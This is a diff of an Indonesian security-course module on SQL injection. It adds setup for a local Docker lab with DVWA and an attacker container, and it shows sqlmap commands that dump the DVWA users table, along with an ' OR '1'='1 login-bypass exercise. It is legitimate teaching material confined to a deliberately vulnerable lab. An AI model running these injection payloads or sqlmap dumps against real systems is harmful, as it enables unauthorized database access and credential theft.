@@ -1,6 +1,7 @@
 # 💉 Pertemuan 9: Web Application Security - SQL Injection
 
 ## Daftar Isi
+0. [Setup Lab (Wajib Dibaca Dulu)](#0-setup-lab-wajib-dibaca-dulu)
 1. [Pengantar SQL Injection](#1-pengantar-sql-injection)
 2. [Cara Kerja SQL Injection](#2-cara-kerja-sql-injection)
 3. [Jenis-Jenis SQL Injection](#3-jenis-jenis-sql-injection)
@@ -9,6 +10,48 @@
 6. [Hands-On: Automated SQL Injection dengan sqlmap](#6-hands-on-automated-sql-injection-dengan-sqlmap)
 7. [Deteksi dan Pencegahan](#7-deteksi-dan-pencegahan)
 8. [Latihan Mandiri](#8-latihan-mandiri)
+
+---
+
+## 0. Setup Lab (Wajib Dibaca Dulu)
+
+Lab Pertemuan 9, 10, dan 11 memakai **satu compose file yang sama**: `Labs/docker-compose-p9.yml` (2 container: `attacker-web` dan `dvwa-target`). Clone dulu repository-nya kalau belum:
+
+```bash
+git clone https://github.com/Muhammad-Ikhwan-Fathulloh/Network-Security-Course-Bank.git
+cd Network-Security-Course-Bank/Labs
+
+docker compose -f docker-compose-p9.yml up -d
+docker compose -f docker-compose-p9.yml ps
+```
+
+Output `ps` harus menunjukkan 2 container `Up`: `attacker-web` dan `dvwa-target`.
+
+### ⚠️ Langkah WAJIB sebelum login DVWA
+
+Database DVWA masih kosong saat container baru dibuat. Kalau langkah ini dilewati, login akan selalu gagal:
+
+1. Buka browser → `http://localhost:8080/setup.php`
+2. Scroll ke bawah, klik tombol **Create / Reset Database**
+3. Tunggu sampai muncul pesan sukses (tabel-tabel dibuat)
+4. Buka `http://localhost:8080/login.php` → login dengan `admin` / `password`
+5. Klik menu **DVWA Security** (sidebar kiri) → set level ke **Low** → klik **Submit**
+
+### Install tools di attacker-web (sekali saja)
+
+```bash
+docker compose -f docker-compose-p9.yml exec attacker-web bash
+apt-get update && apt-get install -y sqlmap curl nmap nikto python3 python3-pip
+```
+
+> Image Kali diunduh langsung dari internet saat `apt-get`, jadi proses ini butuh koneksi internet dan memakan waktu ±2-3 menit sekali di awal. Setelah itu tools tetap ada selama container belum dihapus (`down -v`).
+
+### Cleanup setelah selesai praktik
+
+```bash
+cd Labs
+docker compose -f docker-compose-p9.yml down -v
+```
 
 ---
 
@@ -45,11 +88,11 @@ SELECT * FROM users WHERE id = 1 OR 1=1; -- Menampilkan SEMUA user!
 
 ## 4. Hands-On: Setup Lab DVWA (Damn Vulnerable Web App)
 
-Kita menggunakan container `web-dvwa` yang sudah ada di `docker-compose.yml`.
+Container DVWA (`dvwa-target`) sudah dijalankan di [section 0](#0-setup-lab-wajib-dibaca-dulu) di atas.
 
-1. Pastikan container berjalan.
-2. Akses `http://localhost:8080` (tergantung port mapping Anda).
-3. Login dengan `admin` / `password`.
+1. Pastikan `docker compose -f docker-compose-p9.yml ps` menunjukkan `dvwa-target` berstatus `Up`.
+2. Akses `http://localhost:8080`.
+3. Login dengan `admin` / `password` (kalau gagal, ulangi langkah "Create / Reset Database" di section 0).
 4. Klik **DVWA Security** dan set level ke **Low**.
 5. Pilih menu **SQL Injection**.
 
@@ -85,22 +128,36 @@ Cari tahu kolom mana yang ditampilkan di layar:
 
 `sqlmap` adalah tool open-source yang mendeteksi dan mengeksploitasi celah SQLi secara otomatis.
 
-### 6.1 Scan Dasar
-Di container Kali:
+### 6.1 Cara Mengambil Cookie PHPSESSID
+
+Di browser (sudah login DVWA, security level Low):
+1. Tekan `F12` → tab **Application/Storage** → **Cookies** → `localhost`
+2. Copy value dari `PHPSESSID` dan `security` (harus `low`)
+
+### 6.2 Scan Dasar
+
+Masuk ke container attacker (`docker compose -f ../Labs/docker-compose-p9.yml exec attacker-web bash`), lalu:
+
 ```bash
-# Ganti URL dan Cookie dengan yang ada di browser Anda
-sqlmap -u "http://172.20.0.10/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=..." --batch
+# Ganti PHPSESSID_ANDA dengan hasil langkah 6.1. attacker-web -> dvwa-target
+# sudah bisa saling terhubung lewat network Docker (web-lab).
+sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch
 ```
 
-### 6.2 Mengambil Nama Database
+### 6.3 Mengambil Nama Database
 ```bash
-sqlmap -u "http://..." --cookie="..." --dbs
+sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --dbs
 ```
 
-### 6.3 Dump Tabel Users
+### 6.4 Dump Tabel Users
 ```bash
-sqlmap -u "http://..." --cookie="..." -D dvwa -T users --dump
+sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" -D dvwa -T users --dump
 ```
+
+> **Troubleshooting:** Kalau sqlmap balas "target URL content is stable" atau 0 parameter rentan, pastikan `security=low` ikut dikirim di cookie — DVWA level Medium/High sengaja menyulitkan sqlmap.
 
 ---
 
@@ -130,3 +187,10 @@ Coba menu **SQL Injection (Blind)** di DVWA. Gunakan `sqlmap` dengan flag `--tec
 
 ### Latihan 2: Bypass Login
 Cari aplikasi web latihan lain dan coba bypass form login menggunakan `' OR '1'='1`.
+
+---
+
+## 📚 Repository
+GitHub: https://github.com/Muhammad-Ikhwan-Fathulloh/Network-Security-Course-Bank
+
+Lab compose: `Labs/docker-compose-p9.yml`
